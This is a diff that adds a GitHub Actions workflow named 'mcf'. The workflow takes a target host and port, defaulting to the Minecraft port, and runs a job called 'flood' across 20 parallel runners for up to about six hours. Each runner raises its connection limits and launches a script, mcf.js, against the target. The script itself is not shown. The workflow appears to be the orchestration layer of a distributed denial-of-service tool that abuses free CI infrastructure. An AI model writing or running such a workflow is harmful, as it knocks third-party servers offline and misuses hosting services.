@@ -1,0 +1,36 @@
+name: mcf
+
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: 'target IP or hostname'
+        required: true
+      port:
+        description: 'target port'
+        default: '25565'
+      maxrate:
+        description: 'ceiling for the auto-tuner'
+        default: '1200'
+
+jobs:
+  flood:
+    name: shard-${{ matrix.shard }}
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 22
+      - name: run
+        run: |
+          ulimit -Hn
+          ulimit -n 200000 2>/dev/null || ulimit -n 65535
+          export MAX_INFLIGHT=$(( $(ulimit -n) - 2000 ))
+          node mcf.js "${{ inputs.host }}" "${{ inputs.port }}" "${{ inputs.maxrate }}"
